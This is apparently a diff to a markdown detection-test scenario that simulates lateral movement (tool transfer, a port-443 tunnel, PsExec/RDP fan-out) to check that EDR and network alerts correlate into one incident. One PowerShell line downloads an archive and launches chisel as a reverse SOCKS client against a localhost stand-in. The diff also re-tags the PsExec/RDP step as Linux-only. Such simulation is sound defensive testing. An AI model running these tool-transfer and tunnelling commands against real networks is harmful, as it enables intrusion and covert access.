@@ -65,7 +65,7 @@ echo 'cortexsim-edr-015-lateral-tool-transfer-step-complete'
 **windows**
 
 ```bash
-Invoke-WebRequest https://127.0.0.1/goon.zip -OutFile goon.zip; Start-Process .\chisel.exe -ArgumentList 'client 127.0.0.1:443 R:socks'
+Invoke-WebRequest -UseBasicParsing https://127.0.0.1/goon.zip -OutFile goon.zip; Start-Process .\chisel.exe -ArgumentList 'client 127.0.0.1:443 R:socks'
 ```
 
 </details>
@@ -77,7 +77,7 @@ Invoke-WebRequest https://127.0.0.1/goon.zip -OutFile goon.zip; Start-Process .\
 
 ### 2. T1021.004 — long-lived TCP/443 SSH tunnel to attacker infrastructure
 
-`id: step-02` · identity `svc-backup` · [`T1021.004`](https://attack.mitre.org/techniques/T1021/004/) · platforms `linux` `windows` · descends from `step-01` via `endpoint_network_stitch`
+`id: step-02` · identity `svc-backup` · [`T1021.004`](https://attack.mitre.org/techniques/T1021/004/) · platforms `linux` · descends from `step-01` via `endpoint_network_stitch`
 
 ```bash
 # SAFE-MODE stand-in for the persistent ~15h chisel SSH tunnel over 443.
@@ -92,7 +92,7 @@ echo 'cortexsim-edr-015-tcp443-tunnel-safe-marker'
 
 ### 3. T1021.002 — PsExec / RDP remote-service fan-out to internal peers
 
-`id: step-03` · identity `svc-backup` · [`T1021.002`](https://attack.mitre.org/techniques/T1021/002/) · platforms `windows` · descends from `step-01` via `shared_entity`
+`id: step-03` · identity `svc-backup` · [`T1021.002`](https://attack.mitre.org/techniques/T1021/002/) · platforms `linux` · descends from `step-01` via `shared_entity`
 
 ```bash
 WORK=/tmp/cortexsim_edr015; mkdir -p "$WORK"
@@ -109,7 +109,7 @@ echo 'cortexsim-edr-015-psexec-fanout-step-complete'
 
 ### 4. Correlation-terminal — assert one incident_id spans EDR process lineage + NDR tunnel session
 
-`id: step-04` · identity `root` · [`T1570`](https://attack.mitre.org/techniques/T1570/) · platforms `linux` `windows` · descends from `step-03` via `shared_entity`
+`id: step-04` · identity `root` · [`T1570`](https://attack.mitre.org/techniques/T1570/) · platforms `linux` · descends from `step-03` via `shared_entity`
 
 ```bash
 echo '[SIM-EDR-015] Stitch verification — polling for the stitched lateral-movement incident';
